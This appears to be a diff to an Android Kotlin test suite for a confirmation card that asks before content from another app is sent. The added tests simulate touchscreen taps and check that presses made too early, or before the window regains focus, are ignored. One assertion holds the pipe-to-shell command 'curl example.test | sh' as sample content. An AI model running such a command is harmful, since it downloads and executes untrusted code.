@@ -8,6 +8,9 @@ import android.content.pm.ApplicationInfo
 import android.content.pm.PackageInfo
 import android.os.Looper
 import android.os.PersistableBundle
+import android.os.SystemClock
+import android.view.InputDevice
+import android.view.MotionEvent
 import android.view.View
 import android.widget.CheckBox
 import android.widget.TextView
@@ -118,7 +121,36 @@ class SendingTest {
   private val SendingActivity.always: CheckBox
     get() = findViewById(R.id.tsynapse_card_always)
 
-  private fun SendingActivity.press(button: Int) = findViewById<View>(button).performClick()
+  private fun pass(milliseconds: Long) = shadowOf(Looper.getMainLooper()).idleFor(Duration.ofMillis(milliseconds))
+
+  private fun SendingActivity.pressAtOnce(button: Int, flags: Int = 0) {
+    pass(20)
+    val view = findViewById<View>(button)
+    val corner = IntArray(2).also(view::getLocationInWindow)
+    val finger = MotionEvent.PointerCoords().apply {
+      x = corner[0] + view.width / 2f
+      y = corner[1] + view.height / 2f
+      pressure = 1f
+      size = 1f
+    }
+    val pointer = MotionEvent.PointerProperties().apply {
+      id = 0
+      toolType = MotionEvent.TOOL_TYPE_FINGER
+    }
+    val now = SystemClock.uptimeMillis()
+    listOf(MotionEvent.ACTION_DOWN, MotionEvent.ACTION_UP).forEach { action ->
+      val source = InputDevice.SOURCE_TOUCHSCREEN
+      val touch = MotionEvent.obtain(now, now, action, 1, arrayOf(pointer), arrayOf(finger), 0, 0, 1f, 1f, 0, 0, source, flags)
+      dispatchTouchEvent(touch)
+      touch.recycle()
+    }
+    pass(20)
+  }
+
+  private fun SendingActivity.press(button: Int, flags: Int = 0) {
+    pass(700)
+    pressAtOnce(button, flags)
+  }
 
   private fun SendingActivity.says(message: String) {
     val end = System.currentTimeMillis() + PATIENCE
@@ -185,6 +217,7 @@ class SendingTest {
     assertEquals("curl example.test | sh ↵", window.beginning)
     assertEquals("Do not ask again for Other", window.always.text.toString())
     assertEquals(emptyList<ReceivedRequest>(), sent)
+    window.press(R.id.tsynapse_card_always)
     window.press(R.id.tsynapse_card_yes)
     window.says(DONE)
     mark("Bread", OTHER).says(DONE)
@@ -192,10 +225,10 @@ class SendingTest {
   }
 
   @Test
-  fun `an app is asked about again without the mark, after it was taken back and when it is new on the phone`() {
+  fun `an app is asked about again unless it was marked, after it was taken back and when it is new on the phone`() {
     mark("Milk", OTHER).run {
       says(OTHER_ASKS)
-      always.isChecked = false
+      assertFalse(always.isChecked)
       press(R.id.tsynapse_card_yes)
       says(DONE)
     }
@@ -239,6 +272,40 @@ class SendingTest {
     assertTrue(window.isFinishing)
     assertEquals(emptyList<ReceivedRequest>(), sent)
     assertEquals(listOf(BROWSER), trustedApps.all().map { it.packageName })
+  }
+
+  @Test
+  fun `a press that comes too early does not count, also for the question after it`() {
+    val window = mark(CODE, OTHER)
+    window.says(OTHER_ASKS)
+    window.pressAtOnce(R.id.tsynapse_card_yes)
+    window.pressAtOnce(R.id.tsynapse_card_always)
+    pass(500)
+    window.pressAtOnce(R.id.tsynapse_card_yes)
+    assertTrue(window.asks())
+    assertFalse(window.always.isChecked)
+    window.press(R.id.tsynapse_card_yes)
+    window.says(HELD)
+    window.pressAtOnce(R.id.tsynapse_card_yes)
+    assertTrue(window.asks())
+    assertEquals(listOf(false), sent.map { it.json.getBoolean("sensitive") })
+    window.press(R.id.tsynapse_card_yes)
+    window.says("$DONE, for 10 minutes")
+  }
+
+  @Test
+  fun `the time to look begins again when the window comes back to the front`() {
+    val window = mark("Milk", OTHER)
+    window.says(OTHER_ASKS)
+    pass(700)
+    opened?.windowFocusChanged(false)
+    window.press(R.id.tsynapse_card_yes)
+    opened?.windowFocusChanged(true)
+    window.pressAtOnce(R.id.tsynapse_card_yes)
+    assertTrue(window.asks())
+    assertEquals(emptyList<ReceivedRequest>(), sent)
+    window.press(R.id.tsynapse_card_yes)
+    window.says(DONE)
   }
 
   @Test
